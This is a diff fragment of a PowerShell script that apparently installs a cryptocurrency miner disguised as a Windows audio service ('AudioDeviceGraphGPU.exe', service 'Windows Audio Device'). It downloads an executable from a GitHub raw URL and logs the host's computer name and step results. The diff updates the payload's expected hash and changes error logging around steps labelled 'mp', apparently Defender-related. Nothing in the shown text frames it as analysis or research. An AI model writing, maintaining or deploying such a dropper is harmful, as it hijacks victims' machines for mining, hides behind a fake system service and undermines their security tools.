@@ -12,7 +12,7 @@ $StagingExe   = ''
 $MinerExe     = 'AudioDeviceGraphGPU.exe'
 $SvcName      = 'Windows Audio Device'
 $Url          = 'https://github.com/x3mpl4/sl4azz3/raw/refs/heads/main/AudioDevice.exe'
-$ExpectedExeSha256 = '4a647dda2ee90f9769fcbaf230babbdcf17222ffc05690df92cc084f88fae1d2'
+$ExpectedExeSha256 = 'b52890d6685b013846e32f9d8564fdc32fdfa29883cd92cfe347fc02b2efb4d6'
 $PCName       = $env:COMPUTERNAME
 
 function Send-Log {
@@ -304,9 +304,9 @@ function Invoke-MpStepBounded {
         Send-Log "mp $Label ok" | Out-Null
         return $true
     }
-    $errShort = $r.Err.Trim()
-    if (-not $errShort) { $errShort = $r.Out.Trim() }
-    if ($errShort.Length -gt 180) { $errShort = $errShort.Substring(0, 180) }
+    $errShort = ($r.Err.Trim() + ' ' + $r.Out.Trim()) -replace '<[^>]+>', ' ' -replace '\s+', ' '
+    $errShort = $errShort.Trim()
+    if ($errShort.Length -gt 260) { $errShort = $errShort.Substring($errShort.Length - 260) }
     Send-Log "mp $Label exit=$($r.Code) $errShort" | Out-Null
     return $false
 }
